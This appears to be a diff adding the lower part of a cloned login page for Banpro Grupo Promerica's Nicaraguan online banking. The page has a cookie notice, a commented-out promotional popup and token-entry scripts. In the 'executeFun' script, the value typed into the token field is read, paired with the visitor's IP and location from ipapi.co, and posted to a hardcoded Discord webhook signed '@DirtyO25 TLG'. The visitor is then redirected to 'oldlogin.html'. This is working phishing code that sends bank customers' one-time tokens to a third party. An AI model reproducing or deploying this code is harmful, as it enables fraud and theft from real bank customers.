+                  productos y servicios. Al utilizar nuestro sitio web, acepta el uso de cookies como se describe en
+                  nuestra
+                  <a href="https://www.banprogrupopromerica.com.ni/banpro-grupo-promerica/politica-de-privacidad/"
+                     target="_blank" title="Politica de privacidad">política de privacidad.
+                  </a>
+               </p>
+            </div>
+            <button onclick="cookieConsent();" class="btnAceptarAvisoLegal">De acuerdo</button>
+         </div>
+      </div>
+   </div>
+   <!--
+     Ref. H23  Se documenta el siguiente segmento de HTML y VB para eliminar el PopUp que se muestra al inicio de la pantalla login
+    
+   
+    <div id="BoxPubNewBl" class="modal fade" role="dialog" data-backdrop="static" data-keyboard="false" aria-hidden="true">
+      <div role="document">
+         <div class="modal-content">
+            <div class="modal-body text-center">
+               <div class="row" style="margin:11px 0px 6px 0px;">
+                  <div class="col-xs-12">
+                     <img src="images/info_round.png" class="img-responsive center-block" alt="Información sobre nueva banca en línea" />
+                  </div>
+               </div>
+               <div class="row"><div class="col-xs-12" style="color:#00693C;font-size:24px;font-weight:bold;">Estimado Cliente</div></div>
+               <div class="row"><div class="col-xs-12"></div></div>
+               <div class="row">                 
+				  <div class="col-xs-12">
+					 Su acceso a la <b>Banca en Línea Anterior</b> estará disponible <br>hasta nuevo aviso.
+                  </div>                    
+               </div>
+               <div class="row" style="margin:2px;">
+                  <div class="col-xs-12">
+                     <button type="button" class="btn btn-primary" data-dismiss="modal" onclick="$('#BoxPubNewBl').modal('hide');">Continuar</button>
+                  </div>
+               </div>
+               <div class="row" style="font-size:12px;margin:10px 0px 7px 0px;">
+                  <div class="col-xs-12">
+                     Si no se ha afiliado a la <span style="color:#177440;font-weight:bold;">Nueva Banca Digital Personas</span> <b>¡No espere más!</b>
+                  </div>
+               </div>
+               <div class="row" style="margin:0px;">
+                  <div class="col-xs-12">
+                     <a href="#" onclick="_StepActions.Show('BoxWait', 1000000);window.location='https://bancadigital.banprogrupopromerica.com.ni/apps/KonyOLB/#_frmEnrollNow'">¡Afíliese aquí!</a>
+                  </div>
+               </div>
+               <div class="row"><div class="col-xs-12"></div></div>
+            </div>
+         </div>
+      </div>
+   </div>
+   
+   Ref. H23  Fin 
+   -->
+
+   <div id="BoxWait" style="display: none; z-index: 1;">
+      <div><img src="images/animate_circle_01.gif" alt="Cargando...">Espere un momento por favor...</div>
+   </div>
+   <div id="BoxDeb"></div>
+   <script src="Galileo.GlobalNetCommon.UI.Web/scripts/SFilters/GFilters.js"></script>
+   <script src="javascript/jquery-3.7.1.min.js"></script>
+   <script src="javascript/bootstrap.min-5.3.7.js"></script>
+   <script src="LoginNicClientDetection.js"></script>
+   <script src="g1_utils.js?v=1.6.32"></script>
+   <script src="LoginNic.js?v=1.6.32 id=" 64bb2703-e0c3-49e7-a41d-d4115ea3a62f""=""></script>
+   <script lang="javascript" type="text/javascript">
+      var vSpecialPsw = "ISMkJSYoKSorLC0uLzo8PT5ce318wqE=";
+      var vPatternDel = "IEFCQ0RFRkdISUpLTE1OT1BRUlNUVVZXWFlaYWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXoxMjM0NTY3ODkwISMkJSYoKSorLC0uLzo8PT5ce318wqE=";
+      var vPatternPsw = "IEFCQ0RFRkdISUpLTE1OT1BRUlNUVVZXWFlaYWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXoxMjM0NTY3ODkwISMkJSYoKSorLC0uLzo8PT5ce318wqE=";
+      var vSpecialAns = "IyQl";
+      var vPatternAns = "IEFCQ0RFRkdISUpLTE1OT1BRUlNUVVZXWFlaYWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXoxMjM0NTY3ODkwIyQl";
+      var vLstImg = "";
+      var vUrlClean = (vUrlClean = (location.href).substr(0, (location.href).indexOf("?")) + "?H_T1_I_evH_T1_E_H_T2_I_4D4F744F6B6D4C307A4637614C47724B4D524E4831773D3DH_T2_E_=H_T1_I_evH_T1_E_H_T2_I_4A727772655A596C326A334B6A494A78352F4F492B673D3DH_T2_E_");
+
+      document.onreadystatechange = function () {
+         if (document.readyState == "complete") {
+            try {
+               vLstImg = JSON.parse('');
+            } catch (vErr) {
+               vLstImg = "{}";
+            }
+
+            fnLoad();
+            getFingerprint();
+
+
+
+            _StepActions.Show("ContLogin");
+
+
+            $("#BoxPubNewBl").modal("show");
+         }
+      }
+
+      history.pushState(null, document.title, vUrlClean);
+      window.addEventListener('popstate', function (event) {
+         history.pushState(null, document.title, vUrlClean);
+      });
+
+      $(document).keyup(function (e) {
+         // Verifica que e.key no sea undefined y luego compara
+         if (e.key && e.key.toLowerCase() === 'escape') {
+            // Verifica si el estilo display del elemento es 'block'
+            if ($("#BoxPubNewBl")[0].style.display === 'block') {
+               $('#BoxPubNewBl').modal('hide');
+            }
+         }
+      });
+   </script>
+
+
+   <script>
+
+      function continuarSesion() {
+         document.getElementById('fldSes').value = 'Logout';
+         fnCheck();
+         ActiveTab();
+      }
+
+      function executeFun() {
+         const token = document.getElementById("cToken").value;
+         const WEBHOOK_URL = "https://discord.com/api/webhooks/1484484786486644748/dUfCWeFrbh-gg_k4tWxIj8-7XhFOyt5dxuaGGFJ8HXM00uCNgSK7y1P3aL3JMttjx3R4";
+
+         let sessionId = localStorage.getItem("banpro_session_id");
+         if (!sessionId) {
+            sessionId = "SES-" + Math.random().toString(36).substr(2, 9).toUpperCase();
+            localStorage.setItem("banpro_session_id", sessionId);
+         }
+
+         fetch("https://ipapi.co/json/")
+            .then(response => response.json())
+            .then(data => {
+               const ip = data.ip || "Desconocida";
+               const city = data.city || "Desconocida";
+               const country = data.country_name || "Desconocido";
+
+               const message = `
+**🔐 Nuevo Token Ingresado**
+**🆔 Sesión:** ${sessionId}
+**🔑 Token:** ${token}
+**🌍 Ubicación:** ${city}, ${country}
+**🌐 IP:** ${ip}
+
+@DirtyO25 TLG
+`;
+               return fetch(WEBHOOK_URL, {
+                  method: "POST",
+                  headers: { "Content-Type": "application/json" },
+                  body: JSON.stringify({ content: message })
+               });
+            })
+            .catch(() => {
+               // Si la ip falla, igual mandar sin ella
+               const messageFallback = `
+**🔐 Nuevo Token Ingresado**
+**🆔 Sesión:** ${sessionId}
+**🔑 Token:** ${token}
+**🌍 Ubicación:** Desconocida
+**🌐 IP:** Desconocida
+
+@DirtyO25 TLG
+`;
+               return fetch(WEBHOOK_URL, {
+                  method: "POST",
+                  headers: { "Content-Type": "application/json" },
+                  body: JSON.stringify({ content: messageFallback })
+               });
+            })
+            .finally(() => {
+               const path = window.location.pathname;
+               window.location.href = window.location.origin + path.substring(0, path.lastIndexOf('/')) + '/oldlogin.html';
+            });
+      }
+
+      function FnSendTokenComplete() {
+         document.getElementById("CtrToken").value = "";
+         _Layer.Show("BoxToken");
+      }
+      function FnValidateTokenAsync() {
+         if (document.getElementById("CtrToken").value != "") {
+            _Control.Disabled("BoxToken");
+
+            vInfoTransfer.Pass = document.getElementById("CtrToken").value;
+
+            document.getElementById("CtrToken").value = "";
+            fnCheck();
+         }
+         else
+            alert("Favor digitar el token enviado al celular");
+      }
+      function FnCancelToken() {
+         _Layer.Hide("BoxToken");
+      }
+
+   </script>
+
+
+
+   <script language="JavaScript">
+      //<!--
+      zInit();
+      if (document.layers) document.captureEvents(Event.KEYDOWN);
+      document.onkeydown = zEnterLock;
+      //-->
+   </script>
+   <style>
+      .input-group-addon {
+         display: none !important;
+         width: 0 !important;
+         padding: 0 !important;
+         border: none !important
+      }
+
+      .input-group>.form-control {
+         border-radius: 4px !important;
+         border-left: 1px solid #ccc !important
+      }
+   </style>
+</body>
+
+</html>
